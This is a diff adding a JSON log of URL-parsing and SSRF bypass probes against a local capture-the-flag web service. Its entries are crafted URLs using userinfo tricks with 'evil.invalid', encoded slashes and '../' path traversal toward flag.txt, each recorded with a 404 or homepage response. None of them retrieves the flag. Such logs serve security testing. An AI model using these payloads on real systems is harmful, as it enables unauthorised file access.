@@ -1,0 +1,230 @@
+{
+  "generated_at": 1783152177,
+  "rows": [
+    {
+      "response": {
+        "body_len": 207,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually",
+        "private_origin": false,
+        "sha256": "e9639e3c4681ce85f852fbac48e2eeee5ba51296dbfec57c200d59b76237ab80",
+        "status": 404
+      },
+      "target": "http://127.0.0.1:15081@evil.invalid/flag.txt"
+    },
+    {
+      "response": {
+        "body_len": 207,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually",
+        "private_origin": false,
+        "sha256": "e9639e3c4681ce85f852fbac48e2eeee5ba51296dbfec57c200d59b76237ab80",
+        "status": 404
+      },
+      "target": "http://evil.invalid@127.0.0.1:15081/flag.txt"
+    },
+    {
+      "response": {
+        "body_len": 4398,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>WarehouseHub Ov",
+        "private_origin": false,
+        "sha256": "d857cc216e1ac6c0acdbf0919a4c9aacfef49a9efc5f263f45e07f3d4b94990e",
+        "status": 200
+      },
+      "target": "http://127.0.0.1:15081%2fflag.txt"
+    },
+    {
+      "response": {
+        "body_len": 4398,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>WarehouseHub Ov",
+        "private_origin": false,
+        "sha256": "d857cc216e1ac6c0acdbf0919a4c9aacfef49a9efc5f263f45e07f3d4b94990e",
+        "status": 200
+      },
+      "target": "http://127.0.0.1:15081%252fflag.txt"
+    },
+    {
+      "response": {
+        "body_len": 4398,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>WarehouseHub Ov",
+        "private_origin": false,
+        "sha256": "d857cc216e1ac6c0acdbf0919a4c9aacfef49a9efc5f263f45e07f3d4b94990e",
+        "status": 200
+      },
+      "target": "http://127.0.0.1:15081\\flag.txt"
+    },
+    {
+      "response": {
+        "body_len": 4398,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=\"en\">\n<head>\n  <meta charset=\"utf-8\">\n  <meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">\n  <title>WarehouseHub Ov",
+        "private_origin": false,
+        "sha256": "d857cc216e1ac6c0acdbf0919a4c9aacfef49a9efc5f263f45e07f3d4b94990e",
+        "status": 200
+      },
+      "target": "http://127.0.0.1:15081%5cflag.txt"
+    },
+    {
+      "response": {
+        "body_len": 207,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually",
+        "private_origin": false,
+        "sha256": "e9639e3c4681ce85f852fbac48e2eeee5ba51296dbfec57c200d59b76237ab80",
+        "status": 404
+      },
+      "target": "http://127.0.0.1:15081/%2fflag.txt"
+    },
+    {
+      "response": {
+        "body_len": 207,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually",
+        "private_origin": false,
+        "sha256": "e9639e3c4681ce85f852fbac48e2eeee5ba51296dbfec57c200d59b76237ab80",
+        "status": 404
+      },
+      "target": "http://127.0.0.1:15081/%252fflag.txt"
+    },
+    {
+      "response": {
+        "body_len": 207,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually",
+        "private_origin": false,
+        "sha256": "e9639e3c4681ce85f852fbac48e2eeee5ba51296dbfec57c200d59b76237ab80",
+        "status": 404
+      },
+      "target": "http://127.0.0.1:15081/static/../../../../flag.txt"
+    },
+    {
+      "response": {
+        "body_len": 207,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually",
+        "private_origin": false,
+        "sha256": "e9639e3c4681ce85f852fbac48e2eeee5ba51296dbfec57c200d59b76237ab80",
+        "status": 404
+      },
+      "target": "http://127.0.0.1:15081/static/%2e%2e/%2e%2e/%2e%2e/%2e%2e/flag.txt"
+    },
+    {
+      "response": {
+        "body_len": 207,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually",
+        "private_origin": false,
+        "sha256": "e9639e3c4681ce85f852fbac48e2eeee5ba51296dbfec57c200d59b76237ab80",
+        "status": 404
+      },
+      "target": "https://127.0.0.1:15081/flag.txt"
+    },
+    {
+      "response": {
+        "body_len": 207,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually",
+        "private_origin": false,
+        "sha256": "e9639e3c4681ce85f852fbac48e2eeee5ba51296dbfec57c200d59b76237ab80",
+        "status": 404
+      },
+      "target": "HTTP://127.0.0.1:15081/flag.txt"
+    },
+    {
+      "response": {
+        "body_len": 207,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually",
+        "private_origin": false,
+        "sha256": "e9639e3c4681ce85f852fbac48e2eeee5ba51296dbfec57c200d59b76237ab80",
+        "status": 404
+      },
+      "target": "http:/127.0.0.1:15081/flag.txt"
+    },
+    {
+      "response": {
+        "body_len": 207,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually",
+        "private_origin": false,
+        "sha256": "e9639e3c4681ce85f852fbac48e2eeee5ba51296dbfec57c200d59b76237ab80",
+        "status": 404
+      },
+      "target": "http:////127.0.0.1:15081/flag.txt"
+    },
+    {
+      "response": {
+        "body_len": 207,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually",
+        "private_origin": false,
+        "sha256": "e9639e3c4681ce85f852fbac48e2eeee5ba51296dbfec57c200d59b76237ab80",
+        "status": 404
+      },
+      "target": "http://[::1]/flag.txt"
+    },
+    {
+      "response": {
+        "body_len": 207,
+        "cache": "bypass",
+        "has_flagish": false,
+        "has_sentinel": false,
+        "location": null,
+        "prefix": "<!doctype html>\n<html lang=en>\n<title>404 Not Found</title>\n<h1>Not Found</h1>\n<p>The requested URL was not found on the server. If you entered the URL manually",
+        "private_origin": false,
+        "sha256": "e9639e3c4681ce85f852fbac48e2eeee5ba51296dbfec57c200d59b76237ab80",
+        "status": 404
+      },
+      "target": "http://user:pass@host/%2e%2e/%2e%2e/flag.txt"
+    }
+  ],
+  "sentinel": "r3ctf{LOCAL_SENTINEL_FLAG_PRESENT_PROBE}"
+}
